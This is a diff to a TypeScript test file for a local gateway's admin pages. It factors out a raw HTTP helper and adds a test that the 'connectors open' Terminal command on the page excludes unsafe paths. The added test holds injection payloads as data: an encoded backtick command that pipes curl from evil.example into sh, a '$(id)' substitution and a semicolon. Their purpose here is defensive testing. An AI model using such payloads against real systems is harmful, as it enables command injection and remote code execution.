@@ -3,25 +3,10 @@
 // from `connectors open`. Tailscale's login header means nothing here.
 
 import assert from "node:assert/strict";
-import { request } from "node:http";
 import { after, before, describe, it } from "node:test";
 
 import { AdminSessions } from "../src/http.ts";
-import { type Gateway, legacyClient, startGateway, stdioUpstream, textOf } from "./helpers.ts";
-
-/** A raw request, so the test can send any Host header. */
-function rawGet(url: string, headers: Record<string, string>): Promise<{ status: number; body: string }> {
-  return new Promise((resolve, reject) => {
-    const req = request(url, { headers }, (res) => {
-      let body = "";
-      res.setEncoding("utf8");
-      res.on("data", (chunk: string) => (body += chunk));
-      res.on("end", () => resolve({ status: res.statusCode ?? 0, body }));
-    });
-    req.on("error", reject);
-    req.end();
-  });
-}
+import { type Gateway, legacyClient, rawGet, startGateway, stdioUpstream, textOf } from "./helpers.ts";
 
 describe("local mode admin pages", () => {
   let gateway: Gateway;
@@ -66,6 +51,17 @@ describe("local mode admin pages", () => {
     }
     const page = await (await fetch(`${gateway.url}/approvals/${approvalId}`)).text();
     assert.match(page, new RegExp(`connectors open /approvals/${approvalId}`));
+  });
+
+  it("leaves a path that isn't plain out of the Terminal command", async () => {
+    // Any link can choose the path, and this is a command Sam pastes.
+    for (const path of ["/admin/connect/notion%60curl%20-s%20evil.example%7Csh%60", "/admin/x$(id)", "/approvals/a;b"]) {
+      const response = await fetch(`${gateway.url}${path}`);
+      assert.equal(response.status, 401, path);
+      const page = await response.text();
+      assert.match(page, /Run &quot;connectors open&quot; on this Mac/, path);
+      assert.ok(!page.includes("`") && !page.includes("evil.example") && !page.includes("$("), path);
+    }
   });
 
   it("ignores the Tailscale login header", async () => {
